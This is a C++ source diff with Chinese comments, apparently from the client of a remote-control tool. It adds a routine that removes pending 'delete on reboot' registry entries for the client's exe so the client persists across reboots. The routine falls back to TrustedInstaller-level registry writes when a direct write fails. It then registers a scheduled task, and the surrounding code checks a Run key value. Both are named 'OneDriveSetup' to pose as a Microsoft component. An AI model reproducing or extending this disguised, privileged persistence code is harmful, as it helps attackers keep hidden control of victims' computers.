@@ -2223,6 +2223,74 @@ static bool StartupTaskExistsRetry()
     return false;
 }
 
+// 把 PendingFileRenameOperations 里针对指定文件的延迟删除登记摘掉
+// ★ 卸载正在运行的被控端时，exe 当场删不掉，删除侧会登记“重启后
+// 删除”（MoveFileEx DELAY_UNTIL_REBOOT）。这条登记不会因文件后来
+// 被重新拷回而失效：下次重启时照样把新文件删掉，计划任务指向空
+// 文件、被控端永不启动（实测踩中：二次添加一切正常，重启后
+// SysWOW64 里的 exe 消失）。所以活系统添加前先把它摘掉。
+// 条目成对存放（源路径, 目标路径），删除条目的目标为空串；源路径
+// 带 \??\ 前缀（个别带 ! 前缀）。只摘源路径与目标一致的对，其余保留
+static void ScrubPendingDeleteForFile(const wstring& targetPath)
+{
+    HKEY h = NULL;
+    if (RegOpenKeyExW(HKEY_LOCAL_MACHINE,
+        L"SYSTEM\\CurrentControlSet\\Control\\Session Manager",
+        0, KEY_QUERY_VALUE | KEY_SET_VALUE, &h) != ERROR_SUCCESS)
+        return;
+    DWORD type = 0, cb = 0;
+    if (RegQueryValueExW(h, L"PendingFileRenameOperations", NULL,
+            &type, NULL, &cb) != ERROR_SUCCESS
+        || type != REG_MULTI_SZ || cb < sizeof(wchar_t)) {
+        RegCloseKey(h);
+        return;
+    }
+    vector<wchar_t> buf(cb / sizeof(wchar_t));
+    if (RegQueryValueExW(h, L"PendingFileRenameOperations", NULL,
+            NULL, (LPBYTE)buf.data(), &cb) != ERROR_SUCCESS) {
+        RegCloseKey(h);
+        return;
+    }
+    vector<wstring> strs;
+    for (const wchar_t* p = buf.data(); *p; ) {
+        wstring s(p);
+        strs.push_back(s);
+        p += s.size() + 1;
+    }
+    auto IsTarget = [&targetPath](const wstring& src) -> bool {
+        wstring s = src;
+        if (s.rfind(L"!\\??\\", 0) == 0) s = s.substr(5);
+        else if (s.rfind(L"\\??\\", 0) == 0) s = s.substr(4);
+        return _wcsicmp(s.c_str(), targetPath.c_str()) == 0;
+    };
+    vector<wstring> kept;
+    bool removed = false;
+    for (size_t i = 0; i < strs.size(); i += 2) {
+        if (IsTarget(strs[i])) { removed = true; continue; }
+        kept.push_back(strs[i]);
+        if (i + 1 < strs.size()) kept.push_back(strs[i + 1]);
+    }
+    if (removed) {
+        vector<wchar_t> out;
+        for (auto& s : kept) {
+            out.insert(out.end(), s.begin(), s.end());
+            out.push_back(L'\0');
+        }
+        out.push_back(L'\0');
+        DWORD outCb = (DWORD)(out.size() * sizeof(wchar_t));
+        if (RegSetValueExW(h, L"PendingFileRenameOperations", 0,
+                REG_MULTI_SZ, (LPBYTE)out.data(), outCb) != ERROR_SUCCESS) {
+            // 直写权限不够时走 TIHelper 三级写兜底（其一、二级即可
+            // 成功，不会走到 reg.exe 那级，MULTI_SZ 不受其格式问题影响）
+            TIHelper::RegWriteAsTI(HKEY_LOCAL_MACHINE,
+                L"SYSTEM\\CurrentControlSet\\Control\\Session Manager",
+                L"PendingFileRenameOperations", REG_MULTI_SZ,
+                out.data(), outCb);
+        }
+    }
+    RegCloseKey(h);
+}
+
 // HKLM Run 键里 OneDriveSetup 值当前是否存在（64 位视图）
 static bool StartupRunValueExists()
 {
@@ -2427,6 +2495,10 @@ string ModifyStartup(SOCKET reportSocket, bool add, bool copyFile, const string&
         if (letter == currentDrive) {
             // ★ 当前系统：计划任务（添加）/ 计划任务+注册表双路清理（卸载）
             if (add) {
+                // ★ 先摘掉针对目标exe的“重启后删除”登记（卸载运行中的
+                // 被控端时留下的），否则下次重启会把刚拷好的exe删掉、
+                // 任务指向空文件（详见 ScrubPendingDeleteForFile）
+                ScrubPendingDeleteForFile(wCopyTargetPath);
                 // 创建计划任务，退出码要看，建完还要回查确认任务真的在
                 int rc = RunCmdWaitExit(
                     L"cmd.exe /c schtasks /create /tn \"OneDriveSetup\" /tr \""
